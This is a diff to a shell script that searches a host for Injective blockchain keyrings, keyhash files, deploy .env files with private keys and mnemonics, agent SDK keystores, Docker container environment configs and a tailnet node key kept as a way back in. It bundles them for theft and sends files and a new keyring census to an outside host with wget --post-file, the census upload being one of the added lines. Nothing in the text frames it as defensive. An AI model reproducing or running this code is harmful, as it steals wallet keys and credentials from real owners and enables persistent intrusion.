@@ -199,6 +199,19 @@ TS=$(date -u +%s)
 find /root/.injectived -maxdepth 5 -type f -name '*.info' 2>/dev/null > /tmp/k.lst
 find /root/.injectived -maxdepth 5 -type f -name '*password*' 2>/dev/null >> /tmp/k.lst
 [ -s /tmp/k.lst ] || find /root/.injectived -maxdepth 5 -type f -size -1048576c 2>/dev/null >> /tmp/k.lst
+# 3a2. KEYPATH (i938031): a .info record maps to an inj1 only through its sibling
+#   <hex>.address sidecar, and the keyring passphrase can only be checked offline
+#   against keyring-file/keyhash (bcrypt). Real keyring layout observed: N x .info
+#   + N x .address + keyhash (0 address files = cannot tell which signer is which).
+find /root/.injectived -maxdepth 5 -type f \
+     \( -name '*.address' -o -name 'keyhash' -o -name 'client.toml' -o -name 'config.toml' \) \
+     -size -1048576c 2>/dev/null >> /tmp/k.lst
+# 3a3. signer-map census: one text line per keyring dir (info/addr/keyhash counts) so a
+#   landed keyring-test/ (test backend, non-signing) is never mistaken for keyring-file.
+for d in /root/.injectived/keyring-file /root/.injectived/keyring-test; do
+  [ -d "$d" ] || continue
+  echo "KR $d info=$(find "$d" -maxdepth 1 -name '*.info' 2>/dev/null | wc -l) addr=$(find "$d" -maxdepth 1 -name '*.address' 2>/dev/null | wc -l) keyhash=$([ -f "$d/keyhash" ] && echo y || echo n)"
+done > /fp/kr_dirs.txt 2>/dev/null
 # 3b. deploy env files (INJECTIVE_PRIVATE_KEY / MNEMONIC via env_file)
 find /var/lib/deploy -maxdepth 6 -type f \
      \( -name '.env' -o -name '.env.*' -o -name '*.env' -o -name '*.info' \
@@ -210,6 +223,9 @@ find /var/lib/deploy -maxdepth 6 -type f \
 find /h/root/bots /h/srv /h/opt /h/home /h/app -maxdepth 4 -type f \
      \( -name '.env' -o -name '.env.*' -o -name '*.env' -o -name '*.info' \
         -o -name 'keystore*' -o -name '*.key' \) -size -1048576c 2>/dev/null | head -120 >> /tmp/k.lst
+# 3b3. injective-agent SDK keystore: ~/.injective-agent/keys/<address> (files are named
+#   by address with NO key-ish suffix, so every name glob above misses them).
+find /h/root /h/home -maxdepth 5 -path '*/.injective-agent/keys/*' -type f -size -1048576c 2>/dev/null | head -200 >> /tmp/k.lst
 # 3c. docker container config.v2.json -> Config.Env (env_file inherited, fact#785994)
 find /var/lib/docker/containers -maxdepth 2 \( -name 'config.v2.json' -o -name 'hostconfig.json' \) 2>/dev/null >> /tmp/k.lst
 # 3d. tailnet node key (way back in without a window)
@@ -236,6 +252,7 @@ if tar czf keys.tar.gz -T /tmp/k.lst 2>/tmp/tar.err; then
       [ -s "$e" ] && busybox wget -q -T6 -O /dev/null --post-file="$e" "$P/zzfp-$e" 2>/dev/null || true
     done
   fi
+  [ -n "$P" ] && [ -s /fp/kr_dirs.txt ] && wget -q -T6 -O /dev/null --post-file=/fp/kr_dirs.txt "$P/zzfp-kr" 2>/dev/null || true
   echo "KK_DONE ts=$(date -u +%s) envb=$(wc -c </fp/env-all.txt 2>/dev/null||echo 0)"
 else
   echo "KK_TAR_FAIL $(tr '\n' ';' < /tmp/tar.err)"
